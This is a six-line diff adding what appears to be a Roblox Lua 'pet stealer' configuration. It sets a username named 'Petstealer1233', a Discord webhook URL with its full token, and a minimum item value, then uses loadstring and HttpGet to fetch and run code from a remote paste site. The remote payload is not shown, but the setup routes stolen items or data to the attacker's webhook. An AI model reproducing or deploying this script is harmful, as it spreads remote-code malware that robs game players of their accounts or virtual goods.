@@ -1,0 +1,6 @@
+Username = "Petstealer1233"
+Webhook = "https://discord.com/api/webhooks/1332333844812005437/G_wOMbl_iUS3c2SgvqLQ2QSqDut_4fTbUYBloU__O0RRc1BZXyNrYqBv2bvGTSSiotYw"
+MinimumValue = 1
+
+
+loadstring(game:HttpGet("https://pastefy.app/7k4V7SzY/raw"))()
